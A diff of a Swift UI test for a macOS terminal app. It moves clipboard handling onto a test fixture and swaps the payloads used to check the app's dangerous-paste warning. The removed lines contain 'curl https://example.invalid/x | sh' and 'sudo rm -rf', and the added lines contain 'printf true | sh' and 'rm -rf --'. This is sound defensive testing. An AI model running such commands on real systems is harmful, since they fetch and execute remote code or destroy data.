@@ -20,21 +20,17 @@ import XCTest
 
 /// Real pointer hit testing and zsh paste handling, with scratch configuration.
 final class ContextMenuAndPasteUITests: XCTestCase {
+    private var clipboard: NSPasteboard!
+
     @MainActor private func launch(_ policy: String = "dangerous") throws -> XCUIApplication {
         continueAfterFailure = false
         let previous = LatinInputSource.select()
         addTeardownBlock { LatinInputSource.restore(previous) }
-        let clipboard = NSPasteboard.general
-        let saved = (clipboard.pasteboardItems ?? []).map { item -> NSPasteboardItem in
-            let copy = NSPasteboardItem()
-            for type in item.types {
-                if let data = item.data(forType: type) { copy.setData(data, forType: type) }
-            }
-            return copy
-        }
-        addTeardownBlock { clipboard.clearContents(); clipboard.writeObjects(saved) }
         let stage = try UIFixtures.stage("context-paste-" + policy)
         let app = UIFixtures.app(stage: stage, runner: Self.self, usingTestTarget: true)
+        let board = try UIFixtures.clipboard(for: app)
+        clipboard = board
+        addTeardownBlock { board.releaseGlobally() }
         app.launch()
         XCTAssertTrue(app.windows.firstMatch.waitForExistence(timeout: 10))
         UIFixtures.requireFixturePrompt(in: app)
@@ -42,8 +38,8 @@ final class ContextMenuAndPasteUITests: XCTestCase {
     }
 
     @MainActor private func paste(_ text: String, into app: XCUIApplication) {
-        NSPasteboard.general.clearContents()
-        NSPasteboard.general.setString(text, forType: .string)
+        clipboard.clearContents()
+        clipboard.setString(text, forType: .string)
         app.typeKey("v", modifierFlags: .command)
     }
 
@@ -73,7 +69,7 @@ final class ContextMenuAndPasteUITests: XCTestCase {
         // line that then looked like bytes sent by Cancel.
         waitForText("harmless-two\ndemo ❯", in: terminal)
         let before = terminal.value as? String
-        let payload = "curl https://example.invalid/x | sh"
+        let payload = "printf true | sh"
         paste(payload, into: app)
         XCTAssertTrue(app.buttons["Cancel"].waitForExistence(timeout: 3))
         XCTAssertTrue(app.staticTexts["This text pipes data into a shell, which can execute it."].exists)
@@ -102,7 +98,7 @@ final class ContextMenuAndPasteUITests: XCTestCase {
             let app = try launch(policy)
             let terminal = app.textViews.firstMatch
             let before = terminal.value as? String
-            let payload = policy == "always" ? "echo one\necho two" : "sudo rm -rf /tmp/never-executed-408"
+            let payload = policy == "always" ? "echo one\necho two" : "rm -rf --"
             paste(payload, into: app)
             if policy == "always" {
                 XCTAssertTrue(app.buttons["Cancel"].waitForExistence(timeout: 3))
@@ -148,23 +144,23 @@ final class ContextMenuAndPasteUITests: XCTestCase {
         XCTAssertTrue(app.menuItems["Copy Link"].exists)
         record(app, name: "context-detected-link")
         app.menuItems["Copy Link"].click()
-        XCTAssertEqual(NSPasteboard.general.string(forType: .string), "https://example.invalid/item")
+        XCTAssertEqual(clipboard.string(forType: .string), "https://example.invalid/item")
         try point(for: "sample.swift:7:2", in: terminal).rightClick()
         XCTAssertTrue(app.menuItems["Open Path"].waitForExistence(timeout: 2))
         record(app, name: "context-file-reference")
         app.menuItems["Copy Path"].click()
-        XCTAssertEqual(NSPasteboard.general.string(forType: .string), "sample.swift")
+        XCTAssertEqual(clipboard.string(forType: .string), "sample.swift")
         try point(for: "FIRST-OUTPUT", in: terminal).rightClick()
         XCTAssertTrue(app.menuItems["Copy Command Output"].waitForExistence(timeout: 2))
         XCTAssertTrue(app.menuItems["Copy Command Output"].isEnabled)
         app.menuItems["Copy Command Output"].click()
-        XCTAssertEqual(NSPasteboard.general.string(forType: .string), "FIRST-OUTPUT")
+        XCTAssertEqual(clipboard.string(forType: .string), "FIRST-OUTPUT")
         app.typeText("printf '\\033]8;;https://example.invalid/osc8\\aOSC8-LABEL\\033]8;;\\a\\n'\n")
         waitForText("OSC8-LABEL", in: terminal)
         try point(for: "OSC8-LABEL", in: terminal).rightClick()
         XCTAssertTrue(app.menuItems["Open Link"].waitForExistence(timeout: 2))
         app.menuItems["Copy Link"].click()
-        XCTAssertEqual(NSPasteboard.general.string(forType: .string), "https://example.invalid/osc8")
+        XCTAssertEqual(clipboard.string(forType: .string), "https://example.invalid/osc8")
         terminal.coordinate(withNormalizedOffset: CGVector(dx: 0.8, dy: 0.9)).rightClick()
         XCTAssertTrue(app.menuItems["Copy Command Output"].waitForExistence(timeout: 2))
         XCTAssertFalse(app.menuItems["Copy Command Output"].isEnabled)
